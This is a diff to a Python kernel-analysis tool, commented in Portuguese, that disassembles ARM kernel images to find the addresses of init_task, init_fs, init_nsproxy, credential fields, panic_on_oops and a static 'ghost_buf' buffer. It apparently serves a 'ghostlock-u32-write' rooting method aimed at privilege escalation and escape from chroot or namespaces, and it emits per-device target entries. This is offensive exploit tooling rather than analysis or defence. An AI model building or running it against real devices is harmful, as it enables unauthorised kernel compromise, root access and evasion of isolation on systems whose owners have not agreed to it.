@@ -617,7 +617,8 @@ class KernelAnalyzer:
                 "runqueues", "rb_erase", "current_chrooted", "rq_curr",
                 "rq_idle", "task_fs", "task_nsproxy", "task_real_cred",
                 "task_cred", "fs_root", "mnt_namespace_root", "page_offset",
-                "task_size", "thread_size"]},
+                "task_size", "thread_size", "ghost_buf", "init_task",
+                "init_fs", "init_nsproxy", "panic_on_oops"]},
                 "superroot": {"method": "ghostlock-u32-write", "grsec_block": "TODO",
                               "grsec_lock": "TODO", "flags": {}, "apply": APPLY_FLAGS},
                 "evidence": evidence, "todos": [{"field": "*", "why": "capstone ausente: " + self.cap_error}],
@@ -913,6 +914,130 @@ class KernelAnalyzer:
         except Exception as e:
             mark_todo("task_nsproxy", e, "load/store em switch_task_namespaces")
 
+        # ghostlock v2: init_task (refs de init_cred em real_cred/cred) + init_fs/init_nsproxy
+        try:
+            ic = offsets.get("init_cred")
+            trc = offsets.get("task_real_cred")
+            tc = offsets.get("task_cred")
+            if not (isinstance(ic, int) and isinstance(trc, int) and isinstance(tc, int)):
+                raise ValueError("init_cred/task_real_cred/task_cred ausentes")
+            cands = {}
+            for off in self.ptr_hits(ic):
+                va = self.base + off
+                for key, disp in (("task_real_cred", trc), ("task_cred", tc)):
+                    b = va - disp
+                    if b >= self.base and b < 0xfff00000 and (b & 3) == 0:
+                        cands.setdefault(b, set()).add(key)
+            good = []
+            tfs = offsets.get("task_fs")
+            tns = offsets.get("task_nsproxy")
+            for b, keys in sorted(cands.items()):
+                if keys != {"task_real_cred", "task_cred"}:
+                    continue
+                fs = ns = None
+                for key, out in (("task_fs", "fs"), ("task_nsproxy", "ns")):
+                    off = offsets.get(key)
+                    if isinstance(off, int):
+                        o = self.va_off(b + off)
+                        if 0 <= o <= len(self.raw) - 4:
+                            v = self.u32(o)
+                            if key == "task_fs":
+                                fs = v
+                            else:
+                                ns = v
+                if isinstance(fs, int) and self.base <= fs < 0xfff00000 and isinstance(ns, int) and self.base <= ns < 0xfff00000:
+                    good.append((b, fs, ns))
+            if len(good) != 1:
+                raise ValueError("candidatos init_task=%s" % [hex(x[0]) for x in good])
+            it, fs, ns = good[0]
+            offsets["init_task"] = it
+            offsets["init_fs"] = fs
+            offsets["init_nsproxy"] = ns
+            evidence["init_task"] = (
+                "init_task derivado dos ponteiros para init_cred(0x%x) em task+0x%x e task+0x%x: 0x%x" % (
+                    ic, trc, tc, it))
+            evidence["init_fs"] = "init_task(0x%x)+task_fs(0x%x) = 0x%x" % (it, tfs, fs)
+            evidence["init_nsproxy"] = "init_task(0x%x)+task_nsproxy(0x%x) = 0x%x" % (it, tns, ns)
+        except Exception as e:
+            mark_todo("init_task", e, "refs de init_cred em task_real_cred/task_cred")
+            mark_todo("init_fs", e, "init_task+task_fs")
+            mark_todo("init_nsproxy", e, "init_task+task_nsproxy")
+
+        # ghost_buf: buffer estatico de 20 bytes zerado/copiado por write_CMA_threshold_proc
+        try:
+            if "write_CMA_threshold_proc" not in self.syms:
+                raise ValueError("simbolo write_CMA_threshold_proc ausente")
+            memzero = self.syms.get("__memzero") or self.syms.get("memset")
+            insns = self.disasm("write_CMA_threshold_proc", 0x400)
+            gb = None
+            for i, ins in enumerate(insns):
+                if not (ins.mnemonic.startswith("bl") and memzero and self.branch_targets(ins) == memzero):
+                    continue
+                for j in range(i - 1, max(-1, i - 14), -1):
+                    y = insns[j]
+                    if not y.mnemonic.startswith("mov") or not y.op_str.replace(" ", "").startswith("r0,"):
+                        continue
+                    reg = y.op_str.split(",", 1)[1].strip()
+                    if not reg.startswith("r") or reg == "r0":
+                        break
+                    for k in range(j - 1, max(-1, j - 14), -1):
+                        x = insns[k]
+                        l = self.lit(x)
+                        if l and self.base <= l < 0xfff00000:
+                            try:
+                                if x.mnemonic.startswith("ldr") and x.reg_name(x.operands[0].reg) == reg:
+                                    gb = l
+                                    break
+                            except Exception:
+                                pass
+                    if gb:
+                        break
+                if gb:
+                    break
+            if gb is None:
+                raise ValueError("literal do buffer de 20 bytes nao localizado em write_CMA_threshold_proc")
+            if gb & 3:
+                raise ValueError("ghost_buf desalinhado: 0x%x" % gb)
+            offsets["ghost_buf"] = gb
+            evidence["ghost_buf"] = (
+                "write_CMA_threshold_proc: buffer estatico de 20 bytes (__memzero(...,0x14)) @0x%x" % gb)
+        except Exception as e:
+            mark_todo("ghost_buf", e, "literal em write_CMA_threshold_proc + __memzero 0x14")
+
+        # panic_on_oops: checagem (ldr literal; ldr [reg]; cbz) apos oops_exit em die()
+        try:
+            insns = self.disasm("die", 0x400)
+            ox = self.syms.get("oops_exit")
+            po = None
+            for i, ins in enumerate(insns):
+                if not (ox and ins.mnemonic.startswith("bl") and self.branch_targets(ins) == ox):
+                    continue
+                for j in range(i + 1, min(i + 48, len(insns) - 2)):
+                    x = insns[j]
+                    l = self.lit(x)
+                    if not l or not (self.base <= l < 0xfff00000):
+                        continue
+                    y, z = insns[j + 1], insns[j + 2]
+                    if not (y.mnemonic.startswith("ldr") and z.mnemonic.startswith("cbz")):
+                        continue
+                    try:
+                        m = self.mem(y)
+                        xd = x.reg_name(x.operands[0].reg)
+                        if m and m[1] == 0 and m[0] == xd:
+                            po = l
+                            break
+                    except Exception:
+                        pass
+                if po:
+                    break
+            if po is None:
+                raise ValueError("variavel de panic_on_oops nao localizada em die")
+            offsets["panic_on_oops"] = po
+            evidence["panic_on_oops"] = (
+                "die(): apos oops_exit, ldr literal 0x%x -> ldr [rX] -> cbz decide panic()" % po)
+        except Exception as e:
+            mark_todo("panic_on_oops", e, "padrao ldr literal/ldr/cbz em die apos oops_exit")
+
         # current_chrooted -> cadeia task->nsproxy->mnt_ns->root, fs_root
         try:
             insns = self.disasm("current_chrooted", 0x1a0)
@@ -1043,7 +1168,8 @@ class KernelAnalyzer:
         required = ["_stext", "init_cred", "tcp_wmem_data", "__per_cpu_offset", "runqueues",
                     "rb_erase", "current_chrooted", "rq_curr", "rq_idle", "task_fs",
                     "task_nsproxy", "task_real_cred", "task_cred", "fs_root",
-                    "mnt_namespace_root", "page_offset", "task_size", "thread_size"]
+                    "mnt_namespace_root", "page_offset", "task_size", "thread_size",
+                    "ghost_buf", "init_task", "init_fs", "init_nsproxy", "panic_on_oops"]
         for k in required:
             offsets.setdefault(k, "TODO")
 
@@ -2114,7 +2240,8 @@ def compare_with_known(candidate, known=None):
         fields = ["_stext", "init_cred", "tcp_wmem_data", "__per_cpu_offset", "runqueues",
                   "rq_curr", "rq_idle", "task_fs", "task_nsproxy", "task_real_cred",
                   "task_cred", "fs_root", "mnt_namespace_root", "rb_erase",
-                  "current_chrooted", "page_offset", "task_size", "thread_size"]
+                  "current_chrooted", "page_offset", "task_size", "thread_size",
+                  "ghost_buf", "init_task", "init_fs", "init_nsproxy", "panic_on_oops"]
         for k in fields:
             a = offs.get(k, "TODO")
             b = ko.get(k)
@@ -2123,6 +2250,8 @@ def compare_with_known(candidate, known=None):
             if isinstance(b, int):
                 b = "0x%x" % b
             if not isinstance(a, str) or a == "TODO":
+                if k in ("ghost_buf", "init_task", "init_fs", "init_nsproxy", "panic_on_oops") and b is None:
+                    continue
                 missing.append(k)
             elif str(a).lower() == str(b).lower():
                 matches.append(k)
@@ -2190,7 +2319,8 @@ def make_target_entry(candidate, opts=None, index=0):
     for k in ["_stext", "init_cred", "tcp_wmem_data", "__per_cpu_offset", "runqueues",
               "rq_curr", "rq_idle", "task_fs", "task_nsproxy", "task_real_cred",
               "task_cred", "fs_root", "mnt_namespace_root", "rb_erase",
-              "current_chrooted", "page_offset", "task_size", "thread_size"]:
+              "current_chrooted", "page_offset", "task_size", "thread_size",
+              "ghost_buf", "init_task", "init_fs", "init_nsproxy", "panic_on_oops"]:
         v = offs.get(k, "TODO")
         if isinstance(v, int):
             v = "0x%x" % v
@@ -2371,6 +2501,8 @@ def build_draft(summary, extra_symbols=None):
         "task_nsproxy": "TODO", "task_real_cred": "TODO", "task_cred": "TODO",
         "fs_root": "TODO", "mnt_namespace_root": "TODO", "page_offset": "TODO",
         "task_size": "TODO", "thread_size": "TODO",
+        "ghost_buf": "TODO", "init_task": "TODO", "init_fs": "TODO",
+        "init_nsproxy": "TODO", "panic_on_oops": "TODO",
     }
     return {
         "schema": 1, "updated": time.strftime("%Y-%m-%d"), "_draft": True,
